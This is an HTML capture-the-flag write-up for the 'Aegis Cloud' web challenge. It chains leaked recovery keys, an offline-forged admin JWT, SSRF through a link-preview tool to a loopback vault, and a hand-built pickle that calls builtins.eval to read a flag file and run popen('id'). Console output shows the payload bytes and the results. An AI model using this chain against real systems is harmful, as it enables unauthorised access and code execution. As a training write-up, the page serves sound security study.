@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Aegis Cloud &middot; RAIJIN CTF 2026</title>
+<meta name="description" content="Aegis Cloud writeup: Web, 300 points.">
+<link rel="icon" href="../assets/art/favicon.svg" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display&family=Shippori+Mincho:wght@500;700&family=Outfit:wght@300;400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../theme.css?v=4?v=3">
+</head>
+<body>
+<div class="top"><div class="wrap">
+  <a class="brand" href="../index.html"><b>RAIJIN</b> <span class="jp">CTF 2026</span></a>
+  <nav>
+    <a href="../index.html#tree">Catalogue</a>
+    <a href="../index.html#index">Writeup index</a>
+    <a href="../index.html#creators">Creators</a>
+  </nav>
+</div></div>
+
+<div class="wrap-page">
+  <div class="crumb"><a href="../index.html">RAIJIN CTF 2026</a> &rsaquo; <a href="../index.html#index">writeups</a> &rsaquo; Web</div>
+  <div class="page-head">
+    <img class="storm" src="../assets/art/storm-page.jpg" alt="">
+    <div class="inner">
+    <p class="eyebrow">Web &middot; Hard &middot; 300 points</p>
+    <h1>Aegis Cloud</h1>
+    <p class="byline">Solved by zshrc, Zeraxis.</p>
+    <div class="meta-grid">
+      <div><span>Author / Team</span><b>Zeraxis (player zshrc)</b></div>
+      <div><span>Category</span><b>Web</b></div>
+      <div><span>Difficulty</span><b>Hard</b></div>
+      <div><span>Points</span><b>300</b></div>
+    </div>
+    </div>
+  </div>
+  <article><h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Challenge Overview</span></h2>
+<p>Aegis Cloud is the compliance platform for vendors, auditors and platform operators, and it is very careful. Sessions are signed, API tokens are signed, every call is authorised against a role claim, and the internal services are only reachable from inside. But the platform runs a documentation page for its own API, and that page is honest about what it is. The account you were given belongs to a vendor representative at Northwind Logistics.</p>
+<p>Original challenge description:</p>
+<blockquote>Ok so aegis security (pretend startup energy) spun up their "enterprise cloud platform" for us to break. graybox, you get one boring user account and then you're on your own.  Username: jordan.lee@northwind.io Password: Summer2024!</blockquote>
+<p><code>Author: kuroshiro</code></p>
+<p><strong>What was provided:</strong> The Aegis Cloud console, its API documentation, and a vendor account <code>jordan.lee@northwind.io</code> / <code>Summer2024!</code>.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Initial Analysis</span></h2>
+<p>The hints that pointed the way:</p>
+<ul><li>The API documentation is written for integrators. Read the section on account lookup and the note underneath it.</li><li>The API token is an HS256 JWT and the server looks the signing key up by the subject claim. Where would that key come from?</li><li>The admin console has a link preview tool, and the vault is on the loopback interface, so something has to fetch it for you.</li></ul>
+<p>The API documentation was the first thing I read and it admits the regression in plain text, ticket number included. That said the first bug is an authorization bug, and it said where the useful secret was: the user records carry the recovery keys, and the API token is signed with them.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Methodology</span></h2>
+<p>The documentation of the platform admitted its own regression, so the first step was to read it. The account lookup endpoint then handed me every recovery key on the instance, and because the API token is HS256 signed with the user's own key, I could mint an admin token offline. From the admin console the link preview tool gave me SSRF into the loopback vault, the vault described its own job runner, and the job runner turned out to unpickle with a class allowlist that includes builtins.eval.</p>
+<ul><li>An HS256 JWT is header, payload and signature, and the signature is HMAC-SHA256 over the first two parts with a shared secret. If the server picks the secret by the subject claim, then knowing a user's key lets you mint a token for that user, and for another user if you know their key.</li><li>A cookie based session and a bearer token can coexist on the same request, and the framework does not always merge them. When a cookie is present it may win over the header, which turns a valid admin token into a confusing 403.</li><li>A server side request forgery is a fetch the server performs on your behalf. A link preview feature is a classic carrier, because it is supposed to fetch a URL you give it and show you what came back.</li><li>A pickle is a stack machine, and GLOBAL is the opcode that resolves a module and a class name. A restricted unpickler intercepts that opcode and allows a fixed set of names, so the allowed set is the whole security boundary.</li><li>CPython writes the GLOBAL opcode differently depending on the protocol version. At protocol 2 the builtins module is spelled the Python 2 way, __builtin__, while the server allowlist may be keyed on the Python 3 spelling, and that one character difference is the difference between a rejection and an execution.</li></ul>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Exploitation / Solution</span></h2>
+<h3>Step 1: The leaky endpoint the documentation admits to</h3>
+<p>GET /api/v1/docs documents the account lookup endpoint and then says in as many words that it was supposed to be restricted to platform admins, that a regression in v1.4.2 loosened the check, and that it is tracked as AEGIS-SEC-1040. It returns the full account record including the recovery key, and it needs any valid token, not an admin one. Logging in as jordan.lee at Northwind Logistics and asking for the user list hands me every recovery key on the instance.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 step2.py
+POST /login  jordan.lee@northwind.io / Summer2024!  -&gt; 302, session cookie
+GET  /api/v1/auth/token                    -&gt; HS256 JWT
+uid=1 jordan.lee@northwind.io   user       2KP766AULpnJeF7-RwkUkjFPVTF3bW8D
+uid=2 maria.santos@northwind.io  manager    myEALRWXaYq0zuW_B07xntdUGO8NyE-x
+uid=3 derek.park@aegis-security.io  admin   AegisCloud-2019
+uid=4 lena.voss@aegis-security.io  superadmin Vxl_sF7kev39w__jhw6bTB54N8CENp0u
+uid=5 marcus.hale@meridian.io    user       aDLhFbYAo8UWl-khMRjsmopTm1x5aoG9Dau6cliUBkY
+uid=9 ops-bot@aegis-security.io   bot        aDLhFbYAo8UWl-khMRjsmopTm1x5aoG9Dau6cliUBkY</code></pre>
+<h3>Step 2: Mint an admin token offline</h3>
+<p>The token the server hands out is a plain HS256 JWT, and its signature is HMAC-SHA256 over the header and the payload with the signing key. The server looks that key up by the sub claim, and for derek.park the key is AegisCloud-2019. So I can build the header and the payload myself, set the role to admin, and sign it with that key. The result is a valid admin token, which I verified offline by reproducing the exact signature the server had issued to jordan.lee. One warning: the admin endpoints answer 403 when a session cookie is also present, because the cookie wins over the bearer header, so the admin client must not carry a cookie at all.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 step3.py
+[+] forged admin token, signed with the recovery key of derek.park
+    {&quot;iss&quot;:&quot;aegis-cloud&quot;,&quot;sub&quot;:&quot;3&quot;,&quot;email&quot;:&quot;derek.park@aegis-security.io&quot;,
+     &quot;role&quot;:&quot;admin&quot;,&quot;iat&quot;:...,&quot;exp&quot;:...}
+[!] use a cookie-less client: a session cookie overrides the Bearer header
+    -&gt; /api/v1/admin/users  403 with cookie, 200 without</code></pre>
+<h3>Step 3: The admin surface and the real flag</h3>
+<p>With the admin token the admin endpoints open up: users, secrets, config, audit and a link preview tool. The secrets and config endpoints each carry a flag value, and those are decoys, the flag validator rejects them. The interesting one is the link preview, because it fetches a URL the server chooses to fetch. The admin console also states that the vault microservice listens on 127.0.0.1:9998 while the web app sits on 0.0.0.0:9999, so the vault is only reachable from inside.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 step3.py
+GET /api/v1/admin/users    -&gt; 200
+GET /api/v1/admin/secrets  -&gt; 200 {flag: flag{293a4b...}, vault_token: ...}
+GET /api/v1/admin/config   -&gt; 200 {flag: flag{18293a...}, vault_admin_token: ...}
+[!] both flags are decoys, the validator says ok:false
+POST /api/v1/admin/url-preview?url=...   &lt;- the server fetches it for you
+[+] admin console: web app 0.0.0.0:9999, vault 127.0.0.1:9998</code></pre>
+<h3>Step 4: The vault on the loopback interface</h3>
+<p>The preview endpoint takes the URL as a query parameter and has to be percent encoded completely, because an unescaped ampersand breaks the application's own query parsing and the request turns into a nonsense manifest error. The vault answers on its root without a token by telling us it needs one, and with the token it hands over the whole service description: manifests are signed with HMAC-SHA256 under aegis-job-signing-key-2024, they are pickles of protocol 2 or newer, and a restricted unpickler enforces a class allowlist. Custom headers are not forwarded by the preview tool, so the token only works as a query parameter.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 step10.py
+[+] GET http://127.0.0.1:9998/?token=aegis-internal-vault-2024
+{&quot;service&quot;:&quot;aegis-vault&quot;,&quot;version&quot;:&quot;1.4.2&quot;,&quot;region&quot;:&quot;loopback&quot;,
+ &quot;components&quot;:{&quot;jobs&quot;:&quot;ok&quot;,&quot;kv&quot;:&quot;ok&quot;},
+ &quot;endpoints&quot;:{&quot;jobs_run&quot;:{&quot;path&quot;:&quot;/jobs/run&quot;,
+     &quot;params&quot;:&quot;manifest=&lt;base64 pickle&gt;, sig=&lt;hmac-sha256-hex&gt;&quot;,
+     &quot;key&quot;:&quot;aegis-job-signing-key-2024&quot;,&quot;max_bytes&quot;:4096}},
+ &quot;job_signing&quot;:{&quot;algorithm&quot;:&quot;HMAC-SHA256&quot;,&quot;encoding&quot;:&quot;base64(payload).hex_hmac&quot;,
+                    &quot;key&quot;:&quot;aegis-job-signing-key-2024&quot;}}
+[!] the preview tool does not forward custom headers, tokens go in the query string</code></pre>
+<h3>Step 5: Mapping the class allowlist</h3>
+<p>The runner returns the repr of whatever it unpickles, so a callable that returns a string hands the answer straight back. The allowlist is the whole security boundary, so I probed it: builtins.eval, builtins.getattr, builtins.dict, builtins.list, builtins.set, builtins.frozenset, builtins.tuple, collections.OrderedDict, datetime.datetime and datetime.timedelta are allowed. Everything else is refused with a forbidden class error, including os.system, subprocess.check_output, builtins.exec, builtins.open and copyreg._reconstructor.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 step19.py
+builtins.eval          ALLOWED   {&quot;detail&quot;:&quot;eval expected at least 1 argument&quot;}
+builtins.getattr       ALLOWED   {&quot;detail&quot;:&quot;getattr expected at least 2 arguments&quot;}
+builtins.dict          ALLOWED   {&quot;kind&quot;:&quot;raw&quot;,&quot;ok&quot;:true,&quot;value&quot;:&quot;{}&quot;}
+builtins.list          ALLOWED   ...
+collections.OrderedDict ALLOWED  ...
+datetime.datetime      ALLOWED   ...
+os.system              forbidden {&quot;detail&quot;:&quot;forbidden class: os.system&quot;}
+subprocess.check_output forbidden {&quot;detail&quot;:&quot;forbidden class: subprocess.check_output&quot;}
+builtins.exec          forbidden {&quot;detail&quot;:&quot;forbidden class: builtins.exec&quot;}
+copyreg._reconstructor  forbidden {&quot;detail&quot;:&quot;forbidden class: copyreg._reconstructor&quot;}</code></pre>
+<h3>Step 6: The trap that cost the most time</h3>
+<p>My first payload was built with pickle.dumps and it was rejected with forbidden class __builtin__.eval. The allowlist key is builtins.eval, but CPython writes the GLOBAL opcode of a protocol 2 pickle as the Python 2 spelling of the builtins module, __builtin__, so the name the server saw was never on the list. Hand writing the GLOBAL bytes as cbuiltins, newline, eval, newline fixed it. While I was at it I compared every string encoding and the base64, the BINSTRING and the Python 2 STRING form all work, while protocol 0 is refused outright.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 -c &quot;import pickle;print(repr(pickle.dumps(E(),protocol=2)[:40]))&quot;
+b&quot;\x80\x02c__builtin__\neval\nq\x00X\x1e\x00\x00\x00open(&#x27;/etc/aegis/flag&#x27;)...&quot;
+                 ^^^^^^^^^ the Python 2 spelling, not on the allowlist
+$ python3 step25.py
+proto2_binunicode      -&gt; 200 {&quot;kind&quot;:&quot;raw&quot;,&quot;ok&quot;:true,&quot;value&quot;:&quot;&#x27;<span class="spoiler-inline">RAIJIN{615e...}</span>\n&#x27;&quot;}
+proto2_binstring      -&gt; 200 ok
+proto2_py2string      -&gt; 200 ok
+proto4_stackglobal    -&gt; 200 ok
+py2name (__builtin__)  -&gt; 400 forbidden class: __builtin__.eval
+proto0                -&gt; 400 manifest must be pickle protocol &gt;=2</code></pre>
+<h3>Step 7: The payload and the flag</h3>
+<p>The manifest is a protocol 2 pickle with one GLOBAL for builtins.eval and one string argument, signed with the job key and base64 encoded into the query string. The argument is a file read, and the runner prints the repr of the result, so the flag comes back inside the preview body. The file is the only thing in /etc/aegis, it is 45 bytes including the newline, and the runner executes as the aegis user with uid 999.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 step26.py
+open(&#x27;/etc/aegis/flag&#x27;).read()
+    -&gt; &#x27;<span class="spoiler-inline">RAIJIN{615e709e-4751-434a-be29-855b90968676}</span>\n&#x27;
+__import__(&#x27;os&#x27;).listdir(&#x27;/etc/aegis&#x27;)
+    -&gt; [&#x27;flag&#x27;]
+__import__(&#x27;os&#x27;).popen(&#x27;id&#x27;).read()
+    -&gt; &#x27;uid=999(aegis) gid=999(aegis) groups=999(aegis)\n&#x27;
+$ python3 step25.py
+[+] raw = b&quot;\x80\x02cbuiltins\neval\n(X&lt;len&gt;open(&#x27;/etc/aegis/flag&#x27;).read()tR.&quot;
+[+] sig = HMAC-SHA256(&#x27;aegis-job-signing-key-2024&#x27;, raw)
+[+] GET http://127.0.0.1:9998/jobs/run?manifest=&lt;b64&gt;&amp;sig=&lt;hex&gt;</code></pre>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Flag</span></h2>
+<div class="spoiler"><button class="spoiler-btn" type="button">click to reveal the flag</button><code class="spoiler-flag">RAIJIN{615e709e-4751-434a-be29-855b90968676}</code></div>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Lessons Learned</span></h2>
+<ul><li>Read the documentation of the platform you are attacking. This one described its own regression, and that was the whole first gate.</li><li>If the signing key of a token can be looked up per user, then knowing one user's key lets you mint any other user's token.</li><li>Check which credential wins when two are present. A session cookie that overrides the bearer header turns a valid admin token into a misleading 403.</li><li>Percent encode the whole URL of an SSRF target. One stray ampersand turns the request into a manifest error that looks like the wrong bug.</li><li>A restricted unpickler is a name allowlist, so the exact spelling of the module matters. CPython writes builtins as __builtin__ in protocol 2 pickles, and that cost me the longest hour of the challenge.</li></ul>
+<ul><li><strong>Alternative approaches:</strong> The admin endpoints also expose secrets and config with flag values, but those are decoys and the flag validator rejects them. Reading the flag file through the vault was the only path that produced a real flag.</li><li>The full exploit script is not reproduced here, the commands above are the path that produced the flag.</li></ul>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>References</span></h2>
+<ul><li>Python 3 with urllib for the API calls, and a cookie-less client for the forged admin token</li><li>hmac and hashlib for the JWT and the job signature</li><li>A raw pickle builder, because the standard library writes the builtins module the Python 2 way</li><li>An allowlist sweep that probed roughly 180 class names through the vault and classified the answers</li><li>RFC 7519 for the HS256 JSON Web Token format</li><li>Python pickle protocol 2 and the GLOBAL opcode</li><li>The challenge hint that the house trusts its own clients</li></ul>
+<hr>
+<p>THUNDER. LIGHTNING. FURY.</p></article>
+  <div class="pager"><a href="stormcaller.html"><span>previous</span>Stormcaller</a><a href="kageokuri.html" style="text-align:right"><span>next</span>Kageokuri - The Call from 31 November</a></div>
+  <p class="closing"><svg class="boltmark" viewBox="0 0 24 48" aria-hidden="true">
+    <path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z"/></svg>Thunder. Lightning. Fury.</p>
+</div>
+<script>
+(function(){
+  var reveal=function(el){el.classList.add('revealed')};
+  document.querySelectorAll('.spoiler-btn').forEach(function(b){
+    b.addEventListener('click',function(){reveal(b.parentElement)});
+  });
+  document.querySelectorAll('.spoiler-inline').forEach(function(s){
+    s.addEventListener('click',function(){reveal(s)});
+  });
+  document.querySelectorAll('.shot-cover').forEach(function(b){
+    b.addEventListener('click',function(){b.parentElement.classList.add('revealed')});
+  });
+})();
+</script>
+
+</body>
+</html>
